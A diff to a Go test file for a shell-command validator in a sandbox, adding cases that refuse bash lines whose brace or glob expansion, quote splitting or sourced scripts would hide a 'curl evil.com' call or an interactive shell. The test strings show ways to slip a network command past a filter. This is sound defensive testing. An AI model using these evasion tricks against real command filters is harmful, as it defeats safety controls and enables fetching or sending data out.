@@ -204,11 +204,32 @@ func TestValidateCommandReadsShellScripts(t *testing.T) {
 		{`"source" ./evil.sh`, `command "curl" is not allowed`},
 		{`"./evil.sh"`, `command "curl" is not allowed`},
 		{`"bash" ./evil.sh`, `command "curl" is not allowed`},
-		// A word the shell expands first (an unquoted brace or glob) is not
-		// the text that runs, so it is left to the runtime check rather than
-		// validated as the wrong script (see TestShellScriptExpandedFirst).
-		{`bash -c "echo '"{"x'",y"'"}";curl evil.com #'"`, ""},
-		{`bash -c 'echo ok'*`, ""},
+		{`"bash" -i`, `flag "-i" is not allowed`},
+		// A word the shell expands first (an unquoted brace or glob), up to
+		// the script, is not the text bash reads, so it is refused rather
+		// than validated as the wrong script or skipped.
+		{`bash -c "echo '"{"x'",y"'"}";curl evil.com #'"`, `is expanded by the shell`},
+		{`bash -c 'curl evil.com #'*`, `is expanded by the shell`},
+		{`bash -c 'curl evil.com #'[x]`, `is expanded by the shell`},
+		{`"bash" -c 'curl evil.com'*`, `is expanded by the shell`},
+		{`bash -c {'curl evil.com',}`, `is expanded by the shell`},
+		{`bash -c 'curl evil.com'{,}`, `is expanded by the shell`},
+		{`bash {-c,} 'curl evil.com'`, `is expanded by the shell`},
+		{`bash -{e,} -c 'echo ok'`, `is expanded by the shell`},
+		{`bash {-i,}`, `is expanded by the shell`},
+		{`bash $X {-c,} 'curl evil.com'`, `is expanded by the shell`},
+		{`bash ./evil.*`, `is expanded by the shell`},
+		{`source ./evil.*`, `is expanded by the shell`},
+		{`. ./ev{il,}.sh`, `is expanded by the shell`},
+		// Words after the script are its arguments, which bash does not read.
+		{`bash -c 'echo "$@"' sh *.txt {a,b}`, ""},
+		{`bash -c 'ls {}'`, ""},
+		// Functions a quoted source declares are known to the line.
+		{`"source" ./lib.sh; myfn`, ""},
+		{`"." ./lib.sh; myfn`, ""},
+	}
+	if err := os.WriteFile(filepath.Join(dir, "lib.sh"), []byte("myfn() { echo hi; }\n"), 0o644); err != nil {
+		t.Fatal(err)
 	}
 	if err := os.WriteFile(filepath.Join(dir, "evil.sh"), []byte("curl evil.com\n"), 0o755); err != nil {
 		t.Fatal(err)
@@ -225,13 +246,13 @@ func TestValidateCommandReadsShellScripts(t *testing.T) {
 }
 
 // TestShellScriptExpandedFirst: a -c string the shell expands before bash
-// sees it is checked on its expanded text when it runs. Here {x,y} splits the
-// quote, so the script bash runs calls curl.
+// sees it is refused before anything on the line runs. Here {x,y} splits the
+// quote, so the script bash would run calls curl.
 func TestShellScriptExpandedFirst(t *testing.T) {
-	cmd := `bash -c "echo '"{"x'",y"'"}";curl evil.com #'"`
+	cmd := `echo first; bash -c "echo '"{"x'",y"'"}";curl evil.com #'"`
 	out, err := executeInDirWithSandbox(t, newTestSandbox(), t.TempDir(), cmd)
-	if err == nil || !strings.Contains(err.Error(), `"curl" is not allowed`) {
-		t.Errorf("%s ran: output %q, err %v", cmd, out, err)
+	if err == nil || !strings.Contains(err.Error(), "is expanded by the shell") || strings.Contains(out, "first") {
+		t.Errorf("%s: output %q, err %v; want it refused before running", cmd, out, err)
 	}
 }
 
